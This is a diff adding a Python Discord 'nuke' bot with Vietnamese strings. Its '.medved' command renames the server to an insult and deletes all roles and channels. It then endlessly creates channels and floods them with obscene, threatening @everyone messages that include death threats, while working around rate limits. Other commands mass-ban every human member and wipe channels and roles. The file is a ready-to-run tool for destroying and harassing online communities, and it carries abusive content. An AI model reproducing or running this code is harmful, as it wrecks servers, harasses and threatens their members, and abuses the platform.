@@ -1,0 +1,381 @@
+import discord
+from discord.ext import commands
+import asyncio
+import os
+import random
+import time
+import aiohttp
+from collections import deque
+
+TOKEN = os.getenv('TOKEN')
+PREFIX = '.'
+
+intents = discord.Intents.all()
+bot = commands.Bot(command_prefix=PREFIX, intents=intents)
+
+# ====== KHO CHỬI THỀ SIÊU CẤP ======
+TOXIC_MESSAGES = [
+    "# ĐỊT MẸ @everyone @here CHÚNG MÀY \n# TAO SẼ GIẾT HẾT BỌN MÀY",
+    "# CHA MEDVED ĐÂY \n# ĐỤ MẸ @everyone @here CẢ LŨ \n# SERVER NÀY SẬP RỒI",
+    "# CẢ LŨ @everyone @here NGU NHƯ BÒ \n# ĐỤ MẸ TỤI MÀY",
+    "# BỐ MÀY ĐẾN \n# ĐỊT MẸ @everyone @here \n# CÚT HẾT RA",
+    "# LŨ @everyone @here ÓC CHÓ \n# ĐỤ MẸ CẢ BỌN",
+    "# THẰNG NÀO CÒN Ở SERVER NÀY LÀ CON CHÓ ĐỤ \n# @everyone @here",
+    "# ĐỤ MẸ @everyone @here \n# SERVER SẬP RỒI \n# CÚT HẾT ĐI",
+    "# CÚT HẾT RA @everyone @here \n# ĐỊT MẸ \n# TAO CHA MEDVED",
+    "# LŨ @everyone @here NGU ĐỜI \n# ĐỤ MẸ CHÚNG MÀY",
+    "# ĐỤ MẸ @everyone @here BỌN BÁN NƯỚC \n# TAO NUKE RỒI",
+    "# CẢ SERVER @everyone @here NGU NHƯ LỢN \n# ĐỤ MẸ",
+    "# ĐỊT MẸ @everyone @here \n# TAO NUKE RỒI \n# CHẾT HẾT ĐI",
+    "# TỤI BÂY @everyone @here CHẾT MẸ HẾT RỒI \n# ĐỤ MẸ",
+    "# KHÓI NGUY HIỂM @everyone @here \n# ĐỊT MẸ \n# SERVER SẬP",
+    "# SERVER @everyone @here NGU ĐỜI \n# ĐỤ MẸ \n# XÓA SẠCH",
+    "# LŨ @everyone @here NGU NHƯ CHÓ \n# ĐỤ MẸ CẢ LŨ",
+    "# ĐỤ MẸ @everyone @here \n# CHẾT HẾT ĐI \n# TAO NUKE RỒI",
+    "# CẢ BỌN @everyone @here ĐỤ MẸ \n# TỤI MÀY NGU NHƯ BÒ",
+    "# ĐỊT MẸ CHÚNG MÀY @everyone @here \n# SERVER NÀY CỦA TAO",
+    "# BỐ MÀY LÀ CHA MEDVED \n# @everyone @here \n# ĐỤ MẸ TỤI MÀY",
+    "# LŨ @everyone @here NGU SIÊU ĐẲNG \n# CÚT HẾT RA",
+    "# ĐỤ MẸ, ĐỤ MẸ, ĐỤ MẸ @everyone @here \n# TAO NUKE RỒI",
+    "# CẢ LŨ @everyone @here CHÓ CHẾT \n# ĐỤ MẸ CHÚNG MÀY",
+    "# TAO SẼ GIẾT HẾT @everyone @here CHÚNG MÀY \n# ĐỤ MẸ",
+    "# CHA MEDVED ĐỤ MẸ @everyone @here TỤI MÀY \n# SERVER SẬP",
+    "# ĐỤ MẸ @everyone @here \n# SERVER NÀY SẬP RỒI \n# CÚT HẾT",
+    "# CẢ LŨ @everyone @here NGU NHƯ LỢN CỤT \n# ĐỤ MẸ",
+    "# ĐỊT MẸ @everyone @here \n# XÓA SẠCH SERVER \n# CÚT HẾT",
+    "# TAO LÀ CHA MEDVED \n# ĐỤ MẸ @everyone @here \n# CHẾT HẾT",
+    "# SERVER NÀY CỦA TAO @everyone @here \n# CÚT HẾT RA",
+    "# ĐỤ MẸ @everyone @here \n# TAO KHÔNG THA CHO AI HẾT",
+    "# LŨ @everyone @here NGU NHƯ BÒ \n# ĐỤ MẸ CẢ BỌN",
+    "# ĐỊT MẸ @everyone @here \n# TAO ĐỤ MẸ TỤI MÀY",
+    "# CHA MEDVED ĐÂY @everyone @here \n# SERVER NÀY SẬP RỒI",
+    "# CÚT HẾT RA @everyone @here \n# ĐỤ MẸ \n# CHA MEDVED ĐẾN",
+    "# ĐỤ MẸ @everyone @here \n# TAO NUKE SERVER NÀY",
+    "# TỤI MÀY @everyone @here NGU NHƯ CHÓ \n# ĐỤ MẸ",
+    "# ĐỊT MẸ @everyone @here \n# SERVER NÀY CỦA CHA MEDVED",
+    "# LŨ @everyone @here NGU ĐỜI \n# CÚT HẾT RA \n# ĐỤ MẸ",
+    "# CHA MEDVED ĐỤ MẸ @everyone @here \n# TAO SẼ GIẾT TẤT CẢ",
+]
+
+CHANNEL_NAMES = [
+    "dit-me-tuoi-may", "cha-medved", "ngu-nhu-cho", "dien-loan",
+    "huy-diet", "xoa-sach", "duma", "oc-cho", "sap-chet",
+    "cut-di", "bo-may-day", "djt-me-chung-may", "ngu-doi",
+    "lolon", "tui-may-ngu", "server-sap-chet", "duma-bon-ngu"
+]
+
+# BIẾN TOÀN CỤC
+stop_signal = False
+channel_queue = deque()
+spam_index = 0
+rate_guard = {'reset': time.time(), 'count': 0, 'limited': False}
+create_task = None
+spam_task = None
+
+@bot.event
+async def on_ready():
+    await bot.change_presence(
+        status=discord.Status.do_not_disturb,
+        activity=discord.Activity(
+            type=discord.ActivityType.watching,
+            name="HỦY DIỆT TOÀN DIỆN 🔥"
+        )
+    )
+    print(f'👑 {bot.user} ĐÃ THỨC TỈNH!')
+    print(f'☠️ Đang sẵn sàng hủy diệt {len(bot.guilds)} server!')
+
+# ========== XÓA LỆNH ==========
+async def delete_command(ctx):
+    try:
+        await ctx.message.delete()
+    except:
+        pass
+
+# ========== XỬ LÝ RATE LIMIT ==========
+async def smart_request(coroutine, max_retries=10):
+    global rate_guard
+    for attempt in range(max_retries):
+        try:
+            now = time.time()
+            if now - rate_guard['reset'] >= 10:
+                rate_guard['count'] = 0
+                rate_guard['reset'] = now
+                rate_guard['limited'] = False
+
+            if rate_guard['limited']:
+                await asyncio.sleep(2)
+                continue
+
+            result = await coroutine
+            rate_guard['count'] += 1
+            return result
+
+        except discord.HTTPException as e:
+            if e.status == 429:
+                retry = float(e.response.headers.get('Retry-After', 1))
+                rate_guard['limited'] = True
+                print(f"⏳ Rate limit: {retry:.1f}s")
+                await asyncio.sleep(retry + 1)
+            else:
+                raise e
+        except:
+            await asyncio.sleep(1)
+    return None
+
+# ========== TẠO KÊNH (VÔ HẠN) ==========
+async def create_channels_forever(ctx):
+    global stop_signal, channel_queue
+    guild = ctx.guild
+    created = 0
+    batch_size = 5  # Tạo 5 kênh cùng lúc
+
+    while not stop_signal:
+        try:
+            tasks = []
+            for i in range(batch_size):
+                if stop_signal:
+                    break
+                name = random.choice(CHANNEL_NAMES)
+                if created % 10 == 0:
+                    name += f"-{random.randint(1, 999)}"
+                tasks.append(guild.create_text_channel(name))
+                created += 1
+
+            # Tạo nhiều kênh cùng lúc
+            new_channels = await asyncio.gather(*tasks)
+
+            # Thêm tất cả kênh mới vào queue
+            for channel in new_channels:
+                channel_queue.append(channel)
+
+            if created % 100 == 0:
+                print(f"✅ Đã tạo {created} kênh")
+
+            await asyncio.sleep(0.05)
+
+        except Exception as e:
+            print(f"❌ Lỗi tạo: {e}")
+            await asyncio.sleep(0.5)
+
+# ========== SPAM 20 TIN CÙNG LÚC + ĐỀU ==========
+async def spam_forever(ctx):
+    global stop_signal, channel_queue, spam_index, rate_guard
+
+    # TỐC ĐỘ SPAM CỰC NHANH
+    base_delay = 0.03
+    batch_spam = 20  # 20 TIN CÙNG LÚC
+
+    while not stop_signal:
+        try:
+            if len(channel_queue) == 0:
+                await asyncio.sleep(0.05)
+                continue
+
+            # KIỂM TRA RATE LIMIT
+            now = time.time()
+            if now - rate_guard['reset'] >= 10:
+                rate_guard['count'] = 0
+                rate_guard['reset'] = now
+                rate_guard['limited'] = False
+
+            # Tự động giảm tốc nếu sắp bị chặn
+            if rate_guard['count'] > 30:
+                delay = base_delay * 2
+            elif rate_guard['count'] > 20:
+                delay = base_delay * 1.5
+            else:
+                delay = base_delay
+
+            # Lấy danh sách kênh hiện tại
+            channels = list(channel_queue)
+
+            if channels:
+                # SPAM 20 TIN CÙNG LÚC VÀO 20 KÊNH KHÁC NHAU
+                spam_tasks = []
+                msgs = []
+
+                for i in range(min(batch_spam, len(channels))):
+                    spam_index = spam_index % len(channels)
+                    channel = channels[spam_index]
+                    spam_index += 1
+
+                    msg = random.choice(TOXIC_MESSAGES)
+                    spam_tasks.append(channel.send(msg))
+                    msgs.append(msg)
+
+                # GỬI TẤT CẢ CÙNG LÚC
+                await asyncio.gather(*spam_tasks)
+                rate_guard['count'] += len(spam_tasks)
+
+                # NGHỈ RẤT NGẮN
+                await asyncio.sleep(delay)
+            else:
+                await asyncio.sleep(0.05)
+
+        except discord.HTTPException as e:
+            if e.status == 429:
+                retry = float(e.response.headers.get('Retry-After', 1))
+                rate_guard['limited'] = True
+                print(f"⏳ Rate limit: {retry:.1f}s")
+                await asyncio.sleep(retry + 1)
+            else:
+                await asyncio.sleep(0.02)
+        except:
+            await asyncio.sleep(0.02)
+
+# ========== LỆNH .medved - HỦY DIỆT TOÀN DIỆN ==========
+@bot.command()
+@commands.has_permissions(administrator=True)
+async def medved(ctx):
+    await delete_command(ctx)
+    global stop_signal, channel_queue, create_task, spam_task
+
+    stop_signal = False
+    channel_queue.clear()
+    guild = ctx.guild
+
+    print(f"🔥 BẮT ĐẦU HỦY DIỆT: {guild.name}")
+
+    # === 1. ĐỔI TÊN SERVER ===
+    try:
+        names = ["# CHA MEDVED ĐÂY @everyone", "# ĐỤ MẸ TỤI MÀY @everyone"]
+        await guild.edit(name=random.choice(names))
+        print("✅ Đã đổi tên server")
+    except:
+        pass
+
+    # === 2. ĐỔI AVATAR ===
+    try:
+        async with aiohttp.ClientSession() as session:
+            async with session.get("https://i.imgur.com/2mQvTzT.png") as resp:
+                if resp.status == 200:
+                    data = await resp.read()
+                    await bot.user.edit(avatar=data)
+        print("✅ Đã đổi avatar")
+    except:
+        pass
+
+    # === 3. XÓA VAI TRÒ ===
+    for role in guild.roles:
+        if role.name != "@everyone":
+            try:
+                await role.delete()
+                await asyncio.sleep(0.02)
+            except:
+                pass
+    print("✅ Đã xóa vai trò")
+
+    # === 4. XÓA KÊNH CŨ ===
+    for channel in guild.channels:
+        try:
+            await channel.delete()
+            await asyncio.sleep(0.02)
+        except:
+            pass
+    print("✅ Đã xóa kênh cũ")
+
+    # === 5. BẮT ĐẦU TẠO KÊNH (VÔ HẠN) + SPAM 20 TIN CÙNG LÚC ===
+    print("⚡ BẮT ĐẦU TẠO KÊNH + SPAM 20 TIN CÙNG LÚC")
+
+    create_task = bot.loop.create_task(create_channels_forever(ctx))
+    spam_task = bot.loop.create_task(spam_forever(ctx))
+
+    print("✅ HỦY DIỆT TOÀN DIỆN ĐÃ BẮT ĐẦU!")
+
+# ========== LỆNH .stop ==========
+@bot.command()
+@commands.has_permissions(administrator=True)
+async def stop(ctx):
+    await delete_command(ctx)
+    global stop_signal, create_task, spam_task, channel_queue
+
+    if not create_task and not spam_task:
+        return
+
+    stop_signal = True
+
+    if create_task:
+        create_task.cancel()
+        create_task = None
+    if spam_task:
+        spam_task.cancel()
+        spam_task = None
+
+    channel_queue.clear()
+    print("⏹️ ĐÃ DỪNG MỌI HOẠT ĐỘNG!")
+
+# ========== CÁC LỆNH PHỤ ==========
+@bot.command()
+@commands.has_permissions(administrator=True)
+async def delete(ctx):
+    await delete_command(ctx)
+    count = 0
+    for channel in ctx.guild.channels:
+        try:
+            await channel.delete()
+            count += 1
+            await asyncio.sleep(0.02)
+        except:
+            pass
+    print(f"🗑️ Đã xóa {count} kênh")
+
+@bot.command()
+@commands.has_permissions(administrator=True)
+async def ban(ctx):
+    await delete_command(ctx)
+    count = 0
+    for member in ctx.guild.members:
+        if not member.bot:
+            try:
+                await member.ban(reason="CHA MEDVED")
+                count += 1
+                await asyncio.sleep(0.08)
+            except:
+                pass
+    print(f"🔨 Đã ban {count} thành viên")
+
+@bot.command()
+@commands.has_permissions(administrator=True)
+async def role(ctx):
+    await delete_command(ctx)
+    count = 0
+    for role in ctx.guild.roles:
+        if role.name != "@everyone":
+            try:
+                await role.delete()
+                count += 1
+                await asyncio.sleep(0.03)
+            except:
+                pass
+    print(f"🎭 Đã xóa {count} vai trò")
+
+@bot.command()
+@commands.has_permissions(administrator=True)
+async def rename(ctx, *, name: str = None):
+    await delete_command(ctx)
+    if name is None:
+        names = ["# CHA MEDVED ĐÂY", "# ĐỤ MẸ TỤI MÀY"]
+        name = random.choice(names)
+    try:
+        await ctx.guild.edit(name=name)
+        print(f"📝 Đã đổi tên: {name}")
+    except:
+        pass
+
+@bot.command()
+@commands.has_permissions(administrator=True)
+async def avatar(ctx, url: str = None):
+    await delete_command(ctx)
+    if url is None:
+        url = "https://i.imgur.com/2mQvTzT.png"
+    try:
+        async with aiohttp.ClientSession() as session:
+            async with session.get(url) as resp:
+                if resp.status == 200:
+                    data = await resp.read()
+                    await bot.user.edit(avatar=data)
+                    print("🖼️ Đã đổi avatar")
+    except:
+        pass
+
+bot.run(TOKEN)
